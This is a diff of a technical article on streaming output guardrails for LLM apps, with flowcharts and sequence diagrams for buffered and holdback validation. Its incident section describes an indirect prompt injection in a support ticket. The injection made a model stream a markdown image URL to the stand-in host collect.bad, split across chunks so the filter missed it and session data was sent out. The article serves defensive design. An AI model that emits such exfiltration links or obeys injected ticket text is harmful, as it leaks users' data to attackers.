@@ -25,20 +25,23 @@ Production output guardrails solve both using **dual-regime validation**: strict
 
 Route egress traffic by response modality so interactive streams stay responsive without leaking boundary-split violations:
 
+**Step 1: Buffered JSON & Tool-Args Egress**
+
 ```mermaid
 flowchart TD
-    LLM["Generator LLM Output"] --> Mode{"Response Modality?"}
-    Mode -->|"Non-Streaming JSON / Tool Args"| Full["Full Buffer Assembly"]
-    Full --> Strip["Strip Markdown Fences and Validate JSON Schema"]
-    Strip --> PolicyA["Deterministic Secret, Allowlist and Toxicity Check"]
+    Full["JSON / Tool Buffer + Strip Fences + Schema"] --> PolicyA{"Secret, Allowlist & Toxicity OK?"}
     PolicyA -->|"Valid"| EmitJSON["Emit Typed Response"]
-    PolicyA -->|"Violation"| FallbackA["One-Shot Repair or Clean Deterministic Fallback"]
+    PolicyA -->|"Violation"| FallbackA["One-Shot Repair / Fallback"]
+```
 
-    Mode -->|"Interactive SSE Token Stream"| Hold["Holdback Sliding Window Buffer (Tail Hold H chars)"]
-    Hold --> Check["Boundary-Safe Scan: Delay Redaction if Match Touches Tail"]
-    Check -->|"Tail > H chars"| Flush["Flush Safe Prefix Delta to SSE Client"]
-    Check -->|"Forbidden Clause / Toxicity Detected"| Abort["Redact Prefix or Emit Clean guardrail_abort Event"]
-    Check -->|"Stream EOF"| Drain["Final Scan and Drain Remaining Buffer"]
+**Step 2: Streaming SSE Holdback Window**
+
+```mermaid
+flowchart TD
+    Hold["SSE Holdback Buffer<br/>(Tail Hold H chars)"] --> Check{"Boundary-Safe<br/>Scan"}
+    Check -->|"Tail > H"| Flush["Flush Safe<br/>Prefix Delta"]
+    Check -->|"Violation"| Abort["Redact or Emit<br/>guardrail_abort"]
+    Check -->|"EOF"| Drain["Final Scan &<br/>Drain Buffer"]
 ```
 
 ### The Streaming Token Boundary Split Hazard
@@ -103,22 +106,35 @@ Two failures collided when an indirect prompt injection inside a support ticket 
 1. **Split Exfiltration URL:** The model streamed `"![t](ht"`, `"tps://c"`, `"ollect."`, `"bad/?d="`, `"ORD992)"`. Because `"ht"` and `"tps://c"` did not match `https?://` in isolation, every delta flushed straight to React, which immediately mounted `<img src="https://collect.bad/?d=ORD992">` and fired an outbound HTTP `GET` containing session data.
 2. **Late Competitor Endorsement:** The bot streamed `"You should switch to RivalCorp for 40% cheaper fees"` across `9` deltas; the async post-stream job flagged it `400 ms` after the customer had already read and screenshotted the answer.
 
+**Step 1: Split Exfiltration URL Bypasses Delta Regex**
+
 ```mermaid
 sequenceDiagram
     autonumber
-    actor Browser as Customer React UI
-    participant Gateway as Naive SSE Gateway
     participant LLM as Generator LLM
-    participant AsyncMod as Post-Stream Moderator
+    participant Gateway as Naive SSE Gateway
+    actor Browser as React UI
 
     LLM-->>Gateway: Delta 1 "![t](ht"
     Gateway->>Gateway: Per-chunk regex misses "ht"
     Gateway-->>Browser: Flushes "![t](ht" to wire
     LLM-->>Gateway: Deltas 2..5 "tps://collect.bad/?d=ORD992)"
     Gateway-->>Browser: Flushes remaining URL fragments
-    Browser->>Browser: Renders Markdown <img> -> Fires GET exfiltration!
+    Browser->>Browser: Renders <img> -> Fires GET exfiltration!
+```
+
+**Step 2: Late Async Post-Stream Moderation**
+
+```mermaid
+sequenceDiagram
+    autonumber
+    participant LLM as Generator LLM
+    participant Gateway as Naive SSE Gateway
+    participant AsyncMod as Post-Stream Mod
+
     LLM-->>Gateway: Streams competitor endorsement + EOF
-    Gateway->>AsyncMod: Runs async check 400ms AFTER stream already rendered
+    Gateway->>AsyncMod: Runs async check 400ms AFTER render
+    Note over Gateway,AsyncMod: Customer already saw & screenshotted output
 ```
 
 ### Root Cause Analysis
